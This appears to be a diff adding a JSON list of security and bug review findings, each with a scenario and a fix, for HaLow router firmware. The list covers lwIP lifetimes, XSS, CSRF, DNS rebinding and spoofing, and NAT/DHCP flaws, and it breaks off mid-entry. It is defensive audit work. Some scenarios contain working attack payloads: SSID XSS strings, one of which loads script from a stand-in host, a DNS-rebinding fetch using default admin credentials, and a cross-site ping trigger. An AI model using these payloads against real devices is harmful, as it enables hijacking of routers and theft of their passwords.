@@ -1,0 +1,282 @@
+[
+ {
+  "id": "c00",
+  "file": "portfwd.cpp",
+  "line": 79,
+  "title": "Conn keeps a pointer to a TIME_WAIT pcb that lwIP frees silently, leading to use-after-free in tcp_recved/tcp_close",
+  "scenario": "A WAN client half-closes after sending its request (shutdown(SHUT_WR)). out.eof is set and pump() calls tcp_shutdown(in), so in goes to FIN_WAIT. The LAN server then streams a large response and closes. The in pcb reaches TIME_WAIT while in.pending still holds up to about 64 KB (TCP_WND is 65535) that is waiting on the slow HaLow uplink or a stalled client. Both sides are eof but pending is not empty, so the conn stays used with in.pcb pointing at a TIME_WAIT pcb. lwIP 2.1.3 frees TIME_WAIT pcbs without calling errf, either after 2*MSL (120 s) or at once from tcp_kill_timewait() in tcp_alloc when the 16-entry MEMP_NUM_TCP_PCB pool is full (each relay uses 2 pcbs, and the web UI also needs pc",
+  "fix": "Stop referencing a pcb once both of its directions are done (we have shut its TX and received its FIN). Add `bool txShut;` to Side, then:\n\n1. In pump(), replace line 93 with:\n```\nif (src->eof && !src->pending && dst.pcb && !dst.txShut) {\n  tcp_shutdown(dst.pcb, 0, 1);\n  dst.txShut = true;\n}\nif (dst.pcb && dst.txShut && dst.eof) {\n  detach(dst.pcb);\n  tcp_close(dst.pcb);   // ERR_OK in FIN_WAIT/TIME_WAIT/LAST_ACK; lwIP finishes it on its own\n  dst.pcb = nullptr;\n}\n```\n\n2. In onRecv's FIN branch, "
+ },
+ {
+  "id": "c01",
+  "file": "config.cpp",
+  "line": 417,
+  "title": "W5500 pin numbers are never validated, so they can collide with HaLow SPI, flash/PSRAM, USB or the reset button",
+  "scenario": "The UI or an import sets eth.pins.sck=11 (or 10, 12, 13, 14, 1, 3, 8 or 9, which are the HT-RC3268 HaLow pins in variants/HT-RC3268/pins_arduino.h). eth.mode defaults to ETH_WAN, so netBegin() runs halowBegin() first and then ethBegin()->w5500Probe(), which calls pinMode/digitalWrite and s_ethSpi.begin() on HaLow's SCK/CS/RESET line. That remaps the GPIO matrix away from the running MM6108 SPI bus, so HaLow stops working on every boot. Pins 26-32 (SPI flash) and 33-37 (octal PSRAM on qio_opi builds) can crash the device in a boot loop. Pins 19/20 kill USB-CDC, so the serial console used for recovery is lost. Pin 0 drives the BOOT/factory-reset button line, which disables or falsely triggers ",
+  "fix": "Add pin checks to validate(), run only when c.eth.mode != ETH_OFF:\n- cs, sck, mosi and miso must each be in 0..48 and pass GPIO_IS_VALID_GPIO.\n- rst and int may also be -1.\n- Reject GPIO0 (BOOT/reset button), 19/20 (USB-CDC), 26-32 (SPI flash), 33-37 (when octal PSRAM is used), and the HaLow pins 1, 3, 8, 9, 10, 11, 12, 13, 14.\n- Reject duplicates among the six pins.\n\nRange-check the double in getNum before casting to int8_t; one way is a getPin helper that rejects non-integers or values outside"
+ },
+ {
+  "id": "c02",
+  "file": "index.html",
+  "line": 406,
+  "title": "XSS through a HaLow scan SSID in the 'Use' button's inline onclick (a backslash is not escaped)",
+  "scenario": "A nearby device broadcasts a HaLow SSID such as  \\');alert(1)//  (14 bytes, well under the 32-byte limit). esc() leaves it unchanged because it contains none of & < > \". .replace(/'/g,\"\\\\'\") then turns the ' into \\', so the attribute becomes onclick=\"useHalow('\\\\');alert(1)//')\". The JS string ends right after the escaped backslash and the injected code runs. When the admin presses Diagnostics > HaLow scan and clicks 'Use' on that row, the script runs in the authenticated origin. It can POST /api/config with X-Requested-With to change admin_pass, set remote_admin=true, or flash firmware through /api/ota. Harmless SSIDs that contain a backslash (for example a\\b) are also changed silently, bec",
+  "fix": "At index.html:406, replace the inline JS string literal with a data attribute, the same way scanWifi does: `<button class=\"btn\" data-s=\"${esc(n.ssid)}\" onclick=\"useHalow(this.dataset.s)\">Use</button>`. Because esc() encodes \", the attribute value is safe, and dataset gives back the raw SSID string. For defense in depth, also add ' to esc() as &#39;."
+ },
+ {
+  "id": "c03",
+  "file": "webui.cpp",
+  "line": 25,
+  "title": "Turning remote admin off does not keep WAN hosts out: the check looks at the local address a connection arrived on, not the interface it came from",
+  "scenario": "allowedSource() rejects a connection only when server.client().localIP() equals the WAN netif IP (netIsWanAddress, netmgr.cpp:175). This lwIP is built without LWIP_SINGLE_NETIF and without an IPv4 input hook. ip4_input therefore uses the weak-host model and accepts a packet that arrives on the WAN netif when it is addressed to any of the router's own IPs. A host on the WAN segment connects to the router's LAN IP (for example 192.168.50.1:80) and gets the login prompt even though remote_admin=false. In 'NAT off / plain routing' mode the UI tells the user to add a route to the LAN subnet on the upstream router (index.html:316), so every upstream host can reach the admin page with no extra step",
+  "fix": "In webui.cpp allowedSource(): when remoteAdmin is off, decide by the peer, not the local address. Take IPAddress peer = server.client().remoteIP(). Allow only if peer falls inside an active LAN subnet ((peer & lanCfg(i).mask) == (lanCfg(i).ip & lanCfg(i).mask) for some lanActive(i)), AND peer is not one of the router's own addresses (!netIsLanAddress(peer) && !netIsWanAddress(peer)). The second condition matters because a userspace port-forward relay connecting to the router itself would otherwi"
+ },
+ {
+  "id": "c04",
+  "file": "netmgr.cpp",
+  "line": 442,
+  "title": "HaLow client mode with an open network (empty password) dereferences NULL and boot-loops the router",
+  "scenario": "Set HaLow mode = Client/station with the password left empty. The UI says this is allowed ('Leave empty for an open network'), and so does the 'Use' button after a scan. Line 418 sets pass = nullptr, and line 442 calls HaLow.begin(ssid, nullptr, MMWLAN_OPEN, ...). HalowSTAClass::begin (libraries/wifi-halow/src/HalowSTA.cpp) calls mmosal_safer_strcpy(sta_args.passphrase, passphrase, ...), which is a plain strncpy(dst, src, size) with no NULL check (mmosal.h:1039-1053). The strncpy reads address 0, which raises a LoadProhibited panic. The panic happens in setup() -> netBegin() on every boot. The BOOT-button factory reset and the serial console are only polled from loop(), so neither recovery p",
+  "fix": "In netmgr.cpp:442, pass h.pass (which is never NULL) instead of pass: `HaLow.begin(h.ssid, h.pass, h.pass[0] ? MMWLAN_SAE : MMWLAN_OPEN, h.region);`. Keep `pass` (NULL when empty) for AP() and meshBegin(), whose NULL defaults show they expect it. As defense in depth, consider polling the BOOT button early in setup(), before netBegin(), so a config that crashes the board at boot can still be factory-reset."
+ },
+ {
+  "id": "c05",
+  "file": "portfwd.cpp",
+  "line": 118,
+  "title": "Normal LAST_ACK completion fires errf(ERR_CLSD), and onErr frees the whole conn, silently dropping undelivered pending data",
+  "scenario": "Side X receives FIN first (X.eof, CLOSE_WAIT) while X.pending still holds data the peer cannot accept yet, for example the tail of a LAN server's response waiting on the slow WAN. Side Y then gets FIN with Y.pending empty, so pump(Y) calls tcp_shutdown(X) and X goes to LAST_ACK. tcp_shutdown does not set TF_RXCLOSED, so when the LAN host ACKs our FIN (milliseconds later), tcp_input_delayed_close calls errf(ERR_CLSD). onErr then calls connFree(), which frees X.pending (still undelivered) and tcp_close()s Y. Y is in CLOSE_WAIT with its window fully recved, so it sends a clean FIN. The WAN client gets a truncated response that ends in a normal FIN, so it cannot tell data was lost.",
+  "fix": "static void onErr(void *arg, err_t err) {\n  Side *s = (Side *)arg;   // pcb is already freed by lwIP\n  if (!s) return;\n  s->pcb = nullptr;\n  if (err == ERR_CLSD && s->conn->used) {\n    // Graceful close: our FIN on this side was ACKed (LAST_ACK -> CLOSED).\n    // Keep the conn and finish delivering s->pending to the peer; pump()\n    // will shutdown the peer and connFree() once both sides are drained.\n    pump(s);\n    return;\n  }\n  connFree(s->conn);\n}\n// pump() already tolerates src->pcb == nul"
+ },
+ {
+  "id": "c06",
+  "file": "portfwd.cpp",
+  "line": 209,
+  "title": "UDP per-session socket is bound to ANY and not connected, so any host can inject packets that are relayed to the WAN client",
+  "scenario": "For each session s->in is udp_bind(IP4_ADDR_ANY, 0) with no udp_connect, and udpFromInside relays every datagram it receives to the session client from the forwarded external port, whatever the source. lwIP hands out ephemeral UDP ports sequentially from 0xC000, so they are easy to guess. Any WAN (HaLow) or LAN host can send to router:<ephemeral port> and have its payload delivered to the client as if it came from the forwarded service (spoofing, for example forged game/VoIP/DNS replies). Each injected packet also refreshes s->last, which keeps the session alive.",
+  "fix": "In udpFromOutside, after udp_bind(s->in, IP4_ADDR_ANY, 0) at portfwd.cpp:215, build the rule destination and connect the session pcb so lwIP delivers only datagrams from dstIp:dstPort:\n  ip_addr_t dst; ip_addr_set_ip4_u32(&dst, (uint32_t)cfg.pf[rule].dstIp); IP_SET_TYPE(&dst, IPADDR_TYPE_V4);\n  if (udp_connect(s->in, &dst, cfg.pf[rule].dstPort) != ERR_OK) { udp_remove(s->in); s->in = nullptr; pbuf_free(p); return; }\nThe existing udp_sendto to the same destination keeps working on a connected pcb"
+ },
+ {
+  "id": "c07",
+  "file": "portfwd.cpp",
+  "line": 135,
+  "title": "No idle timeout or keepalive on relayed TCP connections, so orphaned connections hold relay slots and pcbs forever",
+  "scenario": "Neither side has SOF_KEEPALIVE, and onPoll only pumps without enforcing any idle limit. If a WAN client on the lossy HaLow link disappears (roams away, loses power, or its NAT state expires) while the connection is idle, as is typical for SSH/MQTT/telnet sessions, no segment is ever sent. lwIP never times out an idle ESTABLISHED pcb, so onErr never fires and the TcpConn slot plus 2 of the 16 system TCP pcbs stay allocated until reboot. After a handful of such events (only about 7 concurrent relays fit in MEMP_NUM_TCP_PCB=16), onAccept's tcp_new fails and every new forwarded connection, and possibly web UI connections, is refused.",
+  "fix": "In setupSide() (portfwd.cpp), after tcp_poll(...), enable keepalive on each pcb. Both the accepted WAN pcb and the outbound LAN pcb go through setupSide:\n  pcb->so_options |= SOF_KEEPALIVE;\n  pcb->keep_idle  = 120000;  // ms idle before first probe\n  pcb->keep_intvl = 15000;   // ms between probes\n  pcb->keep_cnt   = 4;       // probes before lwIP aborts -> onErr -> connFree\nOptionally, as a backstop, add a uint32_t lastActivity to TcpConn. Update it in onRecv/onSent, and in onPoll call connFree"
+ },
+ {
+  "id": "c08",
+  "file": "webui.cpp",
+  "line": 160,
+  "title": "Runtime config swap (apply=0) races the tcpip thread; port-forward listeners keep old rule indices and read the new cfg.pf table",
+  "scenario": "handleConfigPost (loop task) calls configFromJson, which does a non-atomic `cfg = *c` (config.cpp:475) while the tcpip thread reads cfg in onAccept/udpFromOutside (portfwd.cpp:166-168, 224-226), applyRoutingCb (lanActive/lanCfg/wanNetif) and dnsproxy nameMatches. With POST /api/config?apply=0 no reboot follows, so the listeners stay bound with their old index as `arg`. Example: the rules were [0: tcp 2222->192.168.4.60:22, 1: tcp 8080->192.168.4.50:80]. The admin posts [0: 8080->.50:80]. The listener on :2222 (arg 0) now connects to cfg.pf[0] = 192.168.4.50:80. The old :8080 listener (arg 1) is beyond the new pfCount but still reads the stale cfg.pf[1], because the copy started from the old ",
+  "fix": "Make apply=0 mean \"save only, apply at next boot\". In configFromJson, build and validate into a separate saved copy and have configSave() persist that copy. Netmgr, portfwd and dnsproxy keep reading the boot-time cfg; only the reboot path makes the new config live. One way: give configFromJson an out-parameter (RouterConfig &dst), save from dst, and copy dst into cfg only when no reboot is pending. The webui fields that matter immediately, such as the admin password, would need an explicit copy."
+ },
+ {
+  "id": "c09",
+  "file": "dnsproxy.cpp",
+  "line": 137,
+  "title": "Forged upstream replies are accepted from any host whose source port is 53, and transaction IDs are predictable",
+  "scenario": "onUpstreamReply never checks the reply's source address; it ignores the ip_addr_t argument and checks only `port != 53`. s_up is bound to IP4_ADDR_ANY on one ephemeral port for the whole uptime (line 162). Upstream IDs are a plain counter that starts at 1 at boot (s_nextId++, line 114). An attacker who can send UDP to the router can poison answers for every LAN client. That includes a station on the HaLow/WiFi WAN segment, or a LAN host sending to the router's LAN IP, because s_up listens on all addresses. The attacker sends packets from <any IP>:53 to router:<s_up port> carrying the next few IDs. After a boot or a quiet period the IDs are roughly 1..N, and only one 16K-wide port range needs",
+  "fix": "1. Add the upstream address(es) to `Pending`: store `ups[0]` and `ups[1]` (the ones actually sent to) when forwarding. In `onUpstreamReply`, name the address parameter and drop the reply unless it is IPv4 and `ip4_addr_get_u32(ip_2_ip4(addr))` equals one of the stored upstreams for the matched slot.\n2. Choose `upId` with `(uint16_t)esp_random()`, retrying while it collides with an in-use slot, instead of `s_nextId++`.\n3. Optionally compare the reply's question section with the forwarded query. A"
+ },
+ {
+  "id": "c10",
+  "file": "dnsproxy.cpp",
+  "line": 87,
+  "title": "The 'LAN only' check looks at the destination IP, not the ingress interface, so WAN hosts can use the proxy",
+  "scenario": "lwIP's ip4_input uses the weak host model: a packet arriving on the WAN netif is accepted locally if its destination matches any netif's address. A host on the WAN L2 segment (another STA on the upstream HaLow/WiFi network) can add a route `192.168.x.0/24 via <router WAN IP>` and send queries to the router's LAN IP. ip_current_dest_addr() is then a LAN address, netIsLanAddress() passes, and the router resolves and replies over the WAN. The proxy becomes an open recursive resolver and amplification reflector for the WAN segment: a spoofed victim source gets the upstream's large reply. It also answers router.lan/<hostname> with the LAN IP. The comment on line 84 says WAN clients are excluded, ",
+  "fix": "In netmgr.cpp, add and export (in netmgr.h) a helper `bool netIsLanNetif(const struct netif *n) { for (int i = 0; i < LAN_COUNT; i++) if (lanActive(i) && lanNetif(i) == n) return true; return false; }`. In dnsproxy.cpp onClientQuery, also reject when `!netIsLanNetif(ip_current_input_netif())`. Better still, require that the dst IP is the LAN IP of that same ingress netif. That also prevents a client on LAN A from querying through LAN B's address, so the local answer always returns the IP of the "
+ },
+ {
+  "id": "c11",
+  "file": "config.cpp",
+  "line": 304,
+  "title": "DHCP pools the ESP-IDF dhcps silently rejects pass validation, so the UI shows a range that is not in use",
+  "scenario": "The user sets the Wi-Fi AP LAN pool to 192.168.4.2-192.168.4.254, or picks a /16 LAN 10.0.0.1/16 with pool 10.0.5.10-10.0.5.50. validateLan() accepts both. The IDF 5.1 dhcpserver dhcps_poll_set() then disables any pool larger than DHCPS_MAX_LEASE (0x64 = 100, dhcpserver.h:73) or outside the router IP's /24 (it compares ip>>8). It falls back to router+1..+100 without reporting an error. Clients get .2-.101, or addresses from 10.0.0.x, while the config, status page and logs ('DHCP server 192.168.4.2 - 192.168.4.254') still show the configured range. This affects the Wi-Fi AP (esp_netif dhcps) and the Ethernet LAN (dhcps_new), and can hand out addresses the user reserved for static hosts.",
+  "fix": "Give validateLan() a flag such as `bool espDhcps`. Set it true for the \"Ethernet LAN\" and \"Wi-Fi AP LAN\" calls in validate() and false for the HaLow LAN. Inside the `if (l.dhcp)` block, when the flag is set, add:\n  if (e - s + 1 > 100) { err = String(name) + \": DHCP pool can hold at most 100 addresses\"; return false; }\n  if ((s >> 8) != (ip >> 8) || (e >> 8) != (ip >> 8)) { err = String(name) + \": DHCP pool must be in the same /24 as the router IP\"; return false; }\nThe /24 rule is needed because"
+ },
+ {
+  "id": "c12",
+  "file": "config.cpp",
+  "line": 359,
+  "title": "HaLow region and channel/bandwidth are not checked against the regulatory DB, so a bad import leaves HaLow down",
+  "scenario": "An import or serial 'config set' sets halow.region to 'us' (lowercase), 'XX' or 'FR', or keeps channel 28/bw 8 after switching the region to EU. getStr() copies it and validate() checks only SSID, password length, bw in {0,1,2,4,8} and max_stas. At boot HaLow.init(h.region) and HaLow.AP()/meshBegin() get a region the DB does not know, or a channel/bw pair that region does not have. The AP or mesh logs 'FAILED' and the HaLow LAN or uplink never comes up. The firmware already has the lookup it needs: netChannelsJson() calls mmwlan_lookup_regulatory_domain() and reports 'unknown region'. The UI's raw channel/bw number box (index.html:141) also lets the user enter any channel.",
+  "fix": "In config.cpp, #include \"mmwlan.h\" and \"mmregdb.h\" (netmgr.cpp already uses them). In configFromJson, upper-case c->halow.region after getStr. In validate(), inside `if (c.halow.mode != HALOW_OFF)`, reject the config when the region is not in the DB:\n\n  if (!mmwlan_lookup_regulatory_domain(get_regulatory_db(), c.halow.region)) { err = String(\"HaLow region '\") + c.halow.region + \"' is not in the regulatory database\"; return false; }\n\nAs defense in depth for values already saved in NVS, do the sam"
+ },
+ {
+  "id": "c13",
+  "file": "config.cpp",
+  "line": 337,
+  "title": "A config with no LAN-role interface and remote admin off is accepted, which locks the user out of the web UI",
+  "scenario": "The user disables the Wi-Fi rescue AP (wifi.mode 'off'), sets HaLow to 'sta' (client/uplink) and sets eth.mode 'off'. With one WAN, validate() passes because the lans[] list is empty and nothing requires one. After the reboot, allowedSource() in webui.cpp returns false for every connection arriving on the WAN address (remote_admin defaults to false), and no LAN interface exists. The admin UI is unreachable over the network, and recovery needs the BOOT button held 6 s or the USB serial console. The same happens when an import's unknown mode strings turn interfaces off.",
+  "fix": "In validate() (config.cpp, after the lans[] loop at line ~345), add: `if (n == 0 && !(c.sys.remoteAdmin && wans > 0)) { err = \"At least one LAN interface (Ethernet LAN, Wi-Fi AP or HaLow AP/mesh gateway), or a WAN with remote admin enabled, is required to keep the web UI reachable\"; return false; }`. Also have the importer reject unknown mode strings instead of mapping them to OFF. For example, have wifiModeFrom/halowModeFrom/ethModeFrom report a parse failure and set err=\"unknown wifi.mode 'X'\""
+ },
+ {
+  "id": "c14",
+  "file": "config.cpp",
+  "line": 370,
+  "title": "Port-forward destination IP is not validated; 0.0.0.0 or the router's own address can create a forwarding loop",
+  "scenario": "The port-forward checks in validate() look only at ports. An empty IP field becomes 0.0.0.0 (getIp maps \"\" to 0), or the user types the router's own LAN IP, e.g. udp ext 5000 -> 192.168.50.1:5000. portfwd.cpp binds its listeners to IP4_ADDR_ANY, so the relayed packet or connection arrives back at the same listener. For UDP, each loop creates a new session from a new ephemeral port and evicts the oldest, giving an endless packet storm in the tcpip thread. For TCP, the loop drains all 16 relay connection slots. A dstIp of 0.0.0.0 forwards nowhere, but the rule still shows as 'listening'.",
+  "fix": "Add checks in validate() (config.cpp, inside the pf loop, for enabled rules):\n- Reject dstIp == 0.0.0.0, 255.255.255.255, 127.0.0.0/8 and multicast (224.0.0.0/4).\n- Reject dstIp equal to any active LAN IP, or to the static WAN IP when !wan.dhcp.\n- Reject dstIp that is the network or broadcast address of an active LAN subnet.\n\nExample:\n  uint32_t d = ipU32(c.pf[i].dstIp);\n  if (!d || d == 0xFFFFFFFF || (d >> 24) == 127 || (d >> 28) == 0xE) { err = \"port forward: invalid destination IP\"; return fa"
+ },
+ {
+  "id": "c15",
+  "file": "config.cpp",
+  "line": 475,
+  "title": "New config replaces the live cfg before reboot, and is never rebooted into with apply=0 or a failed save",
+  "scenario": "configFromJson() copies the new struct into the global cfg from the web/loop task. tcpip-thread callbacks (applyRoutingCb, ethDhcpStartCb, and portfwd onAccept/udpFromOutside reading cfg.pf[rule].dstIp/dstPort by index) read cfg at the same time, so the copy can be read half-written. POST /api/config?apply=0 (webui.cpp:160), or any configSave() failure (webui.cpp:159 returns 500 without rebooting), leaves the device running the old interfaces with the new cfg indefinitely. Old listeners keep their old rule index, so after rules are reordered or removed, port forward #i sends traffic to the new rule i's host and port, or reads rules beyond pfCount. lanActive()/configWanIf() report the new rol",
+  "fix": "Keep the global cfg untouched until the new config is saved and the device reboots:\n1. Split configFromJson into a parse-and-validate step that fills a caller-supplied RouterConfig, e.g. `bool configParse(const char*, RouterConfig&, String&)`. configLoad keeps writing cfg (it runs at boot, before any netif or listener exists).\n2. Change configToJson to take a `const RouterConfig&`, and add `configSave(const RouterConfig&)`.\n3. In handleConfigPost and the serial 'config set' path (HaLowRouter.ino"
+ },
+ {
+  "id": "c16",
+  "file": "webui.cpp",
+  "line": 211,
+  "title": "GET routes with side effects (/api/scan/wifi, /api/scan/halow, /api/ping) have no CSRF protection",
+  "scenario": "checkPost/X-Requested-With applies only to POST routes. An admin who has logged in has Basic credentials cached for the router's origin, and browsers send them with cross-site subresource requests. A malicious page loads <img src=\"http://192.168.4.1/api/ping?count=10&host=victim\"> or /api/scan/wifi in a loop. Each ping blocks the web server and loop() for up to count*2500+3000 = 28 s, and makes the router ping a host the attacker chooses. When Wi-Fi is in AP-only mode, WiFi.scanNetworks() calls WiFi.enableSTA(true) (WiFiScan.cpp:75), so a cross-site request switches the radio to AP+STA permanently and makes the AP go off-channel during each scan, which drops its clients. HaLow scans are also",
+  "fix": "1. In webui.cpp, add a guard for side-effecting GETs. The simplest way is to have the lambdas for /api/scan/halow and /api/scan/wifi, plus handlePing, call checkPost() instead of checkAuth(). It already checks auth and the header, and does not care about the HTTP method.\n2. In web/index.html:328, make api() always send the header, by merging `headers:{'X-Requested-With':'fetch',...(o.headers||{})}` into the fetch options. The scan and ping GETs then pass the check. Other reads can keep using che"
+ },
+ {
+  "id": "c17",
+  "file": "webui.cpp",
+  "line": 31,
+  "title": "No Host-header check, so DNS rebinding can take over a router that still has the default admin/admin credentials",
+  "scenario": "No handler checks the Host header, and the factory credentials are admin/admin (config.cpp:95-96). Nothing forces the password to be changed. A LAN user visits attacker.example, which rebinds its DNS name to 192.168.4.1. The attacker's script is now same-origin with the router. It calls fetch('/api/config', {method:'POST', headers:{Authorization:'Basic YWRtaW46YWRtaW4=', 'X-Requested-With':'x'}, body: ...}) to enable remote_admin and set a new password, or uploads firmware through /api/ota. The X-Requested-With CSRF defense does nothing against a same-origin request.",
+  "fix": "1. **Add a Host check in webui.cpp.** Add a static bool hostAllowed() helper:\n   - Take h = server.hostHeader() and strip any \":port\" suffix.\n   - Accept h when it is empty (HTTP/1.0 clients).\n   - Accept h when it equals server.client().localIP().toString(), meaning any IP literal of the interface the request arrived on.\n   - Accept h when it matches, case-insensitively, cfg.sys.hostname, hostname + \".lan\", hostname + \".local\", \"router.lan\" or \"router\". These are the same names that nameMatches"
+ },
+ {
+  "id": "c18",
+  "file": "index.html",
+  "line": 406,
+  "title": "Stored XSS from a HaLow scan SSID in the 'Use' button's onclick",
+  "scenario": "The scan row builds onclick=\"useHalow('${esc(n.ssid).replace(/'/g,\"\\\\'\")}')\". esc() does not escape backslashes. A nearby attacker can beacon the 32-byte SSID \\');import('//ev.il/x')// . After the replace, this becomes '\\\\');import(...)//: the escaped backslash closes the string and the rest runs as script when the admin clicks 'Use'. The script runs on the router origin with the cached Basic-auth credentials and can set X-Requested-With. It can therefore GET /api/config?export=1 (admin, Wi-Fi and HaLow passwords) or POST a new config. An SSID that just contains a backslash also breaks the button.",
+  "fix": "In index.html:406, replace the 'Use' cell with `<button class=\"btn\" data-s=\"${esc(n.ssid)}\" onclick=\"useHalow(this.dataset.s)\">Use</button>`. esc() already escapes \" and &, so the value stays inside the double-quoted attribute, and dataset returns the decoded raw SSID with no JS-string parsing involved."
+ },
+ {
+  "id": "c19",
+  "file": "netmgr.cpp",
+  "line": 347,
+  "title": "DHCP pools larger than 100 addresses (or touching the broadcast address) are silently replaced; the log and UI report the configured pool",
+  "scenario": "validateLan (config.cpp:303-309) accepts any pool inside the subnet, e.g. Wi-Fi LAN 192.168.4.2-192.168.4.254. IDF 5.1.2's esp_netif_dhcps_option rejects end-start+1 > 100 (confirmed in libesp_netif.a: movi 100 / bltu) and also rejects start>=end and an end at the broadcast address. The return value at line 347 is ignored, so the AP keeps the 11-address pool that softAPConfig set (192.168.4.2-.12). Line 358 still logs the configured range followed by '(ok)'. The ETH server (dhcps_set_option_info at line 260) and the HaLow library's server both go through dhcps_start, which has the same 100-address check (confirmed in liblwip.a). On failure dhcps_start falls back to router IP+1..+100. After a",
+  "fix": "1. In validateLan (config.cpp:303-309), when dhcp is on, also require:\n   - (e - s) <= 100 (DHCPS_MAX_LEASE; this allows up to 101 addresses)\n   - (s >> 8) == (ip >> 8) and (e >> 8) == (ip >> 8), because IDF only accepts a pool in the router's own /24\n   - s and e are neither the network address nor the broadcast address\n2. For the Wi-Fi AP LAN (cfg.wifi.lan), also require a mask from /24 to /28.\n3. In wifiApDhcpSetup, check the esp_err_t from esp_netif_dhcps_option(ESP_NETIF_REQUESTED_IP_ADDRES"
+ },
+ {
+  "id": "c20",
+  "file": "netmgr.cpp",
+  "line": 203,
+  "title": "Traffic between two NAT-enabled LANs is broken (esp-lwip NAPT translates LAN-to-LAN flows and never reverses them)",
+  "scenario": "In the default base layout, the Wi-Fi AP LAN and the HaLow LAN both have nat=true, so ip_napt_enable_netif is called on both. In this liblwip.a, ip_napt_forward only checks inp->napt (it never reads outp->napt). As a result, a Wi-Fi client 192.168.4.x opening a connection to a HaLow station 192.168.50.y is source-NATed to 192.168.50.1. ip4_input only calls ip_napt_recv when the input netif's napt flag is clear. The station's reply arrives on the HaLow netif, which has napt=1, so it is never un-NATed and is delivered to the router's own stack and dropped. Ethernet-LAN-to-Wi-Fi and Ethernet-LAN-to-HaLow traffic fails the same way. If only one side has NAT enabled, the reply path is translated ",
+  "fix": "This lwIP has no per-output-interface NAPT control, so no full fix is possible in firmware. Document the limit in the README and in the UI help next to the per-LAN NAT toggle: with NAT on, a LAN can reach the WAN, but connections between LANs only work when NAT is off on the LAN that answers (the destination side). Show a warning when more than one LAN with NAT is active. The README's double-NAT section should also note that NAT must be off on both LANs for two-way routing between them."
+ },
+ {
+  "id": "c21",
+  "file": "index.html",
+  "line": 132,
+  "title": "Changing the HaLow region loads the channel list for the previous region",
+  "scenario": "The region <select> has an inline onchange=\"loadChannels()\". That target-phase handler runs before the document-level 'change' listener that calls readField and updates C.halow.region. loadChannels builds its URL from C.halow.region synchronously, so after switching US->EU it fetches and shows the US channel table. A channel the user then picks from that list is saved with region EU. After the reboot, HaLow.AP/meshBegin either fail (the HaLow link goes down) or run on an unintended channel. Switching back shows the EU list.",
+  "fix": "Make loadChannels take the region as a parameter: `async function loadChannels(rg){if(!C)return;rg=rg||C.halow.region;...api('/api/channels?region='+encodeURIComponent(rg))...}` and change line 132 to `onchange=\"loadChannels(this.value)\"`. Alternatively, remove the inline onchange and add `if(i.dataset.k==='halow.region')loadChannels();` to the document change listener on line 352, after readField. Optionally, after a region change, clear C.halow.channel when it is not in the new list, so a stal"
+ },
+ {
+  "id": "c22",
+  "file": "netmgr.cpp",
+  "line": 140,
+  "title": "netWanUp/status ignore link state, so a HaLow WAN with a static IP always reports 'up' and the WAN watchdog never fires",
+  "scenario": "netifIp() only checks netif_is_up(). libmmipal.a imports netif_set_up, netif_set_link_up and netif_set_link_down but never netif_set_down. With HaLow client/mesh-point as the WAN and a static WAN IP, the static address is set at init and stays even when the station is not associated or loses the AP. netWanUp() therefore returns true from boot onward. wan.up shows 'connected' and wan.down_s stays 0. The sys.wan_watchdog_min reboot (line 551) never triggers, and the default route stays on the dead HaLow link. The same applies to a DHCP WAN for as long as the address is kept after link loss.",
+  "fix": "Require link state for the WAN only, and leave netifIp() alone because the LAN NAPT/DHCP code uses it. In netmgr.cpp add:\n  static uint32_t wanIpIfLinked() {\n    struct netif *n = wanNetif();\n    if (!n || !netif_is_up(n) || !netif_is_link_up(n)) return 0;\n    if (configWanIf(cfg) == WAN_HALOW && cfg.halow.mode == HALOW_STA && HaLow.status() != WL_CONNECTED) return 0;\n    return ip4_addr_get_u32(netif_ip4_addr(n));\n  }\nThen use it in netWanUp(), netWanIp(), netIsWanAddress() and for `wanIp` in a"
+ },
+ {
+  "id": "c23",
+  "file": "portfwd.cpp",
+  "line": 162,
+  "title": "Callbacks read live cfg.pf[rule] by an index captured at startup, so a config change before reboot redirects existing listeners and races the struct copy",
+  "scenario": "Listeners keep the rule index i from boot, but onAccept (lines 162-164) and udpFromOutside (lines 218-220) read cfg.pf[rule].dstIp/dstPort at packet time in the tcpip thread. configFromJson does cfg = *c from the web server task (config.cpp:475). The reboot comes 1.5 s later (webui.cpp:163), or never when POST /api/config is sent with apply=0. In that window, deleting or reordering rule 0 makes connections to the old rule-0 external port go to whatever host:port is now cfg.pf[0]. A rule removed from the list (index >= new pfCount) still forwards with stale data, and a newly disabled rule keeps forwarding, which can expose a LAN service the admin did not intend to expose. The unsynchronized s",
+  "fix": "Add a module-private table to portfwd.cpp, for example `struct ActiveRule { bool udp; uint32_t dstIp; uint16_t dstPort; uint16_t extPort; }; static ActiveRule s_rules[MAX_PORT_FORWARDS]; static uint8_t s_ruleCount;`. Fill it inside startCb, which runs in the tcpip thread, from cfg.pf[i] at startup. In onAccept, udpFromOutside and portFwdStatusJson use only s_rules[rule], and have the status loop iterate s_ruleCount rather than cfg.pf. Doing this alone means an apply=0 save leaves the running for"
+ },
+ {
+  "id": "c24",
+  "file": "netmgr.cpp",
+  "line": 404,
+  "title": "HaLow GOT_IP overwrites s_wanDns even when HaLow is a LAN (AP / mesh gateway)",
+  "scenario": "halowEvent copies HaLow.dnsIP(0/1) into s_wanDns on every ARDUINO_HALOW_EVENT_GOT_IP without checking configWanIf(cfg)==WAN_HALOW (compare line 481, which checks ETH_WAN). HaLow.dnsIP() just returns lwIP's global dns_getserver(n). In HaLow AP mode that global may hold the value mmipal set from HaLow.config(..., dns=lanDnsFor(LAN_HALOW)), which is the router's own HaLow IP 192.168.50.1 when the DNS proxy is on. Example: Ethernet WAN with a static IP and the WAN DNS fields left blank (validate() allows it), HaLow AP LAN, DNS proxy on. netUpstreamDns(0) falls through to s_wanDns[0] = 192.168.50.1. The proxy then forwards every query to itself over loopback, each hop is accepted as a LAN query a",
+  "fix": "1. **netmgr.cpp:404:** only copy HaLow DNS when configWanIf(cfg) == WAN_HALOW, and skip a zero value. For example: `if (ev == ARDUINO_HALOW_EVENT_GOT_IP && configWanIf(cfg) == WAN_HALOW) { IPAddress d0 = HaLow.dnsIP(0), d1 = HaLow.dnsIP(1); if ((uint32_t)d0) s_wanDns[0] = d0, s_wanDns[1] = d1; }`\n\n2. **The main fix, in netUpstreamDns():** before returning `over`, `st` or `s_wanDns[idx]`, reject any candidate where netIsLanAddress(x) or netIsWanAddress(x) is true, and fall back to 1.1.1.1 / 8.8.8"
+ },
+ {
+  "id": "c25",
+  "file": "netmgr.cpp",
+  "line": 212,
+  "title": "Router's own resolver (dns_setserver) is set only once, so lwIP's DHCP client later overwrites the DNS override",
